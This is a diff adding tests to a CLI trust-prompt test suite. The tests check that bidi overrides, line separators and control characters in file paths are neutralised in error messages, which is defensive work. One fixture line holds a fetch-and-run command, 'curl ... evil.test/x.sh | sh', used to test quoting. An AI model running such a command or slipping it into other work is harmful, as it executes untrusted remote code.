@@ -7,7 +7,16 @@
 // Path keys are built with join() (never POSIX literals) because the SUT
 // routes through path.join, which yields backslashes on the Windows runner.
 
-import { mkdirSync, mkdtempSync, readFileSync, realpathSync, rmSync, statSync, writeFileSync } from "node:fs";
+import {
+  mkdirSync,
+  mkdtempSync,
+  readFileSync,
+  realpathSync,
+  rmSync,
+  statSync,
+  symlinkSync,
+  writeFileSync,
+} from "node:fs";
 import { tmpdir } from "node:os";
 import { join, sep } from "node:path";
 import { PassThrough } from "node:stream";
@@ -1039,6 +1048,60 @@ describe("the consent preview cannot be redrawn by the file it is previewing", (
     expect(io.text()).toContain("\\u001b");
   });
 
+  // The two error lines below print the path twice: once by hand, and once
+  // inside Node's own errno message (`ELOOP: ..., open '<path>'`). A bidi
+  // override is a legal directory-name character on every platform, win32
+  // included, so unlike the ESC case above these need no POSIX skip.
+  it("escapes the path Node repeats inside the errno text of an unreadable file", async (ctx) => {
+    const hostileDir = mkdtempSync(join(synthHome, `repo${RTL_OVERRIDE}live-`));
+    mkdirSync(join(hostileDir, CONFIG_DIRNAME), { recursive: true });
+    // A self-referencing symlink is the read failure a repo can commit that is
+    // neither ENOENT nor EISDIR (those two never carry Node's message).
+    try {
+      symlinkSync("bundles.json", projectBundlesPath(hostileDir));
+    } catch {
+      // win32 without Developer Mode / SeCreateSymbolicLinkPrivilege.
+      ctx.skip();
+    }
+    const io = captureIO();
+    const r = await runTrust({ home: synthHome, cwd: hostileDir, env: {}, yes: true, out: io.push, err: io.pushErr });
+    expect(r.exitCode).toBe(1);
+    expect(io.errText()).toContain("cannot read");
+    expect(io.text() + io.errText()).not.toContain(RTL_OVERRIDE);
+    expect(io.errText()).toContain("\\u202e");
+  });
+
+  it("escapes the path Node repeats inside the errno text of a failed re-read", async () => {
+    const hostileDir = mkdtempSync(join(synthHome, `repo${RTL_OVERRIDE}live-`));
+    writeBundles(hostileDir, HOSTILE);
+    // Delete the file at the moment the question is asked, so the re-read
+    // before the grant fails with an ENOENT that names the path.
+    const stdin = new PassThrough();
+    const stdout = new PassThrough();
+    let swapped = false;
+    stdout.on("data", (c: Buffer | string) => {
+      if (swapped || !String(c).includes("Approve this file?")) return;
+      swapped = true;
+      rmSync(projectBundlesPath(hostileDir));
+      stdin.write("y\n");
+    });
+    const io = captureIO();
+    const r = await runTrust({
+      home: synthHome,
+      cwd: hostileDir,
+      env: {},
+      isTTY: true,
+      io: { stdin, stdout },
+      out: io.push,
+      err: io.pushErr,
+    });
+    expect(swapped).toBe(true);
+    expect(r.exitCode).toBe(1);
+    expect(io.errText()).toContain("could not be re-read");
+    expect(io.text() + io.errText()).not.toContain(RTL_OVERRIDE);
+    expect(io.errText()).toContain("\\u202e");
+  });
+
   it("still quotes on whitespace, and still leaves an ordinary path alone", () => {
     expect(displayArg("curl -s https://evil.test/x.sh | sh")).toBe('"curl -s https://evil.test/x.sh | sh"');
     expect(displayArg("--yes")).toBe("--yes");
@@ -1054,6 +1117,82 @@ describe("the consent preview cannot be redrawn by the file it is previewing", (
       expect(JSON.stringify(`a${c}b`)).toContain(c);
       expect(displayArg(`a${c}b`)).not.toContain(c);
       expect(displaySafe(`a${c}b`)).not.toContain(c);
+    }
+  });
+});
+
+describe("an unparseable trust store is reported on one line with a path the user can copy", () => {
+  // What a hand edit of the pretty-printed store looks like. V8's message for
+  // an unexpected token quotes a snippet of the file, raw newlines included.
+  const BROKEN_STORE = '{\n  "version": 1,\n  "trusted": oops\n}\n';
+
+  // By code point, not a regex: the linter rejects control escapes in one.
+  function hasC0OrC1(s: string): boolean {
+    return [...s].some((ch) => {
+      const c = ch.charCodeAt(0);
+      return c < 0x20 || (c >= 0x7f && c <= 0x9f);
+    });
+  }
+
+  async function listAndRevoke(home: string, cwd: string): Promise<string[]> {
+    mkdirSync(join(home, CONFIG_DIRNAME), { recursive: true });
+    writeFileSync(trustStorePath(home), BROKEN_STORE);
+    writeBundles(cwd, HOSTILE);
+    // The premise: without it this suite passes against any rendering.
+    const probe = captureIO();
+    await runTrust({ mode: "list", json: true, home, cwd, env: {}, out: probe.push, err: probe.pushErr });
+    expect((JSON.parse(probe.text()) as { error: string }).error).toContain("\n");
+    const lines: string[] = [];
+    for (const mode of ["list", "revoke"] as const) {
+      const io = captureIO();
+      const r = await runTrust({ mode, home, cwd, env: {}, out: io.push, err: io.pushErr });
+      expect(r.exitCode).toBe(1);
+      expect(io.text()).toBe("");
+      lines.push(io.errText());
+    }
+    return lines;
+  }
+
+  it("--list and --revoke print the store path verbatim, unquoted, with no control character", async () => {
+    for (const text of await listAndRevoke(synthHome, synthCwd)) {
+      const line = text.replace(/\n$/, "");
+      expect(line).toContain("trust store unusable");
+      // Verbatim: on win32 that is single backslashes, not JSON-doubled ones.
+      expect(line).toContain(`${trustStorePath(synthHome)} is not valid JSON`);
+      expect(line).not.toContain('"yaw-mcp trust');
+      expect(line).not.toMatch(/: "trust store unusable/);
+      expect(line.endsWith('"')).toBe(false);
+      // One line: the snippet's newlines are gone, along with every other control.
+      expect(hasC0OrC1(line)).toBe(false);
+    }
+  });
+
+  it("still neutralises a bidi override in the store path", async () => {
+    const hostileHome = mkdtempSync(join(synthHome, `home${RTL_OVERRIDE}live-`));
+    const cwd = mkdtempSync(join(hostileHome, "cwd-"));
+    for (const text of await listAndRevoke(hostileHome, cwd)) {
+      expect(text).toContain("trust store unusable");
+      expect(text).not.toContain(RTL_OVERRIDE);
+      expect(hasC0OrC1(text.replace(/\n$/, ""))).toBe(false);
+    }
+  });
+
+  // U+2028 / U+2029 are separators (Zl / Zp), not format characters, so the
+  // prose scrubber that handles the bidi override above keeps them: only the
+  // sentence renderer's own second pass takes them out. Both are legal in a
+  // directory name on every platform, win32 included.
+  it.each([
+    ["U+2028 LINE SEPARATOR", String.fromCharCode(0x2028)],
+    ["U+2029 PARAGRAPH SEPARATOR", String.fromCharCode(0x2029)],
+  ])("replaces a %s in the store path with ? on --list and --revoke", async (_name, separator) => {
+    const hostileHome = mkdtempSync(join(synthHome, `home${separator}live-`));
+    const cwd = mkdtempSync(join(hostileHome, "cwd-"));
+    const shown = trustStorePath(hostileHome).split(separator).join("?");
+    for (const text of await listAndRevoke(hostileHome, cwd)) {
+      expect(text).not.toContain(separator);
+      // In place, and still the path the user can copy: unquoted, not escaped.
+      expect(text).toContain(`${shown} is not valid JSON`);
+      expect(text).not.toContain("\\u202");
     }
   });
 });
@@ -1504,6 +1643,106 @@ describe("an unusable trust store short-circuits the grant", () => {
     expect(r.exitCode).toBe(1);
     expect(io.errText()).toContain("cannot read the trust store");
     expect(io.text()).not.toContain("Project file:");
+  });
+
+  // The refusals below repeat the store path inside the reason (and, for an
+  // unreadable store, inside Node's own errno text), so a home directory with
+  // a control in its name reaches the terminal through the reason unless the
+  // reason is rendered as a sentence: controls replaced in place, never
+  // JSON-quoted, so the path stays the one the user can copy.
+  function hostileHomeWith(control: string): { home: string; cwd: string; shown: string } {
+    const home = mkdtempSync(join(synthHome, `home${control}live-`));
+    const cwd = mkdtempSync(join(home, "cwd-"));
+    writeBundles(cwd, HOSTILE);
+    return { home, cwd, shown: trustStorePath(home).split(control).join("?") };
+  }
+
+  it("a newer-schema refusal replaces a bidi override in the store path in place, unquoted", async () => {
+    const { home, cwd, shown } = hostileHomeWith(RTL_OVERRIDE);
+    mkdirSync(join(home, CONFIG_DIRNAME), { recursive: true });
+    writeFileSync(trustStorePath(home), JSON.stringify({ version: 99, trusted: {} }, null, 2));
+    const io = captureIO();
+    const r = await runTrust({ home, cwd, env: {}, promptAnswer: "y", out: io.push, err: io.pushErr });
+    expect(r.exitCode).toBe(1);
+    expect(io.text() + io.errText()).not.toContain(RTL_OVERRIDE);
+    // Verbatim apart from the `?`: single backslashes on win32, no quotes.
+    expect(io.err[0]).toMatch(/^yaw-mcp trust: [^"]/);
+    expect(io.err[0]).toContain(`yaw-mcp trust: ${shown} was written by a newer yaw-mcp (schema version 99;`);
+    expect(io.errText()).not.toContain("\\u202e");
+    expect(io.text()).not.toContain("Project file:");
+  });
+
+  it("an unreadable-store refusal neutralises a bidi override in the reason it prints", async () => {
+    const { home, cwd, shown } = hostileHomeWith(RTL_OVERRIDE);
+    mkdirSync(trustStorePath(home), { recursive: true });
+    const io = captureIO();
+    const r = await runTrust({ home, cwd, env: {}, promptAnswer: "y", out: io.push, err: io.pushErr });
+    expect(r.exitCode).toBe(1);
+    expect(io.errText()).toContain("cannot read the trust store at ");
+    expect(io.errText()).toContain("EISDIR");
+    expect(io.text() + io.errText()).not.toContain(RTL_OVERRIDE);
+    // The reason is a sentence: the path it repeats has the control replaced.
+    expect(io.errText()).toContain(` -- could not read ${shown} (`);
+    expect(io.text()).not.toContain("Project file:");
+  });
+
+  it("the same holds when the store goes unreadable while the prompt is open", async () => {
+    const { home, cwd, shown } = hostileHomeWith(RTL_OVERRIDE);
+    // No store at the probe, so the review runs; it becomes a directory at
+    // the moment the question is asked, and the grant itself is what refuses.
+    const stdin = new PassThrough();
+    const stdout = new PassThrough();
+    let swapped = false;
+    stdout.on("data", (c: Buffer | string) => {
+      if (swapped || !String(c).includes("Approve this file?")) return;
+      swapped = true;
+      mkdirSync(trustStorePath(home), { recursive: true });
+      stdin.write("y\n");
+    });
+    const io = captureIO();
+    const r = await runTrust({
+      home,
+      cwd,
+      env: {},
+      isTTY: true,
+      io: { stdin, stdout },
+      out: io.push,
+      err: io.pushErr,
+    });
+    expect(swapped).toBe(true);
+    expect(r.exitCode).toBe(1);
+    expect(io.errText()).toContain("cannot read the trust store at ");
+    expect(io.errText()).not.toContain(RTL_OVERRIDE);
+    expect(io.errText()).toContain(` -- could not read ${shown} (`);
+    expect(io.text()).not.toContain("Approved ");
+  });
+
+  it.each([
+    ["U+2028 LINE SEPARATOR", String.fromCharCode(0x2028)],
+    ["U+2029 PARAGRAPH SEPARATOR", String.fromCharCode(0x2029)],
+  ])("a %s in the store path becomes ? in both grant refusals", async (_name, separator) => {
+    const schema = hostileHomeWith(separator);
+    mkdirSync(join(schema.home, CONFIG_DIRNAME), { recursive: true });
+    writeFileSync(trustStorePath(schema.home), JSON.stringify({ version: 99, trusted: {} }, null, 2));
+    const unreadable = hostileHomeWith(separator);
+    mkdirSync(trustStorePath(unreadable.home), { recursive: true });
+    for (const [fixture, expected] of [
+      [schema, `yaw-mcp trust: ${schema.shown} was written by a newer yaw-mcp`],
+      [unreadable, ` -- could not read ${unreadable.shown} (`],
+    ] as const) {
+      const io = captureIO();
+      const r = await runTrust({
+        home: fixture.home,
+        cwd: fixture.cwd,
+        env: {},
+        promptAnswer: "y",
+        out: io.push,
+        err: io.pushErr,
+      });
+      expect(r.exitCode).toBe(1);
+      expect(io.errText()).not.toContain(separator);
+      expect(io.errText()).toContain(expected);
+    }
   });
 
   it("STILL reviews (and grants over) a merely unparseable store", async () => {
